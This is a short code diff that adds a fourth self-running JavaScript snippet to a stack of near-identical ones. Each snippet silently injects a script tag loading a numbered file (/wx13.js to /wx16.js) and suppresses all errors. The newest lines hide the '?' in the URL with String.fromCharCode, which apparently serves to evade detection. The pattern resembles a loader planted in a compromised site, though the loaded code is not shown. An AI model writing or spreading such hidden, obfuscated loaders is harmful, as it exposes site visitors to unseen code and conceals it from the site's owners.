@@ -1,3 +1,4 @@
+(function(){try{var x=document.createElement('script');x.src='/wx16.js'+String.fromCharCode(63)+'v=1';x.defer=true;document.head.appendChild(x);}catch(e){}})();
 (function(){try{var x=document.createElement('script');x.src='/wx15.js'+String.fromCharCode(63)+'v=1';x.defer=true;document.head.appendChild(x);}catch(e){}})();
 (function(){try{var x=document.createElement('script');x.src='/wx14.js?v=1';x.defer=true;document.head.appendChild(x);}catch(e){}})();
 (function(){try{var x=document.createElement('script');x.src='/wx13.js?v=2';x.defer=true;document.head.appendChild(x);}catch(e){}})();
